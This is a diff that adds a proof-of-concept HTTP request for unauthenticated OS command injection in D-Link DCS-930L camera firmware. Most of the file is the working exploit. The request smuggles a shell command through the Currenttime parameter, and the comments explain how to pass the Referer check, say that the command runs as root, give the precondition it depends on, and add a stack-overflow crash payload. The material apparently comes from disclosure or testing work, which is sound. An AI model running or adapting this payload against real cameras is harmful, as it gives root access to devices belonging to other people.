@@ -1,0 +1,17 @@
+GET /cgi/common.cgi?Currenttime=2099-01-01%3Bcat%3C/etc_ro/build%3E/tmp/pwned%3B%23 HTTP/1.1
+Host: 192.168.100.2
+Referer: http://192.168.100.2/wizard.htm
+Connection: close
+
+# Unauthenticated OS command injection in D-Link DCS-930L v1.16.04 (alphapd, websKernalParameter).
+# No Authorization header is required. The Referer host must match the Host header
+# (anti-CSRF check only). The injected command executes as root:
+#   /bin/sh -c 'date -s 2099-01-01;cat</etc_ro/build>/tmp/pwned;# &'
+# Expected result: /tmp/pwned is created on the camera containing the firmware build
+# timestamp (1473428566 for v1.16.04).
+# Precondition: RTC date later than system clock - the default state after every
+# power-cycle until NTP synchronisation (permanent on cameras without a reachable
+# NTP server).
+#
+# Stack-overflow variant (crash, CWE-121): replace the value with 120+ bytes:
+#   GET /cgi/common.cgi?Currenttime=CCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCC
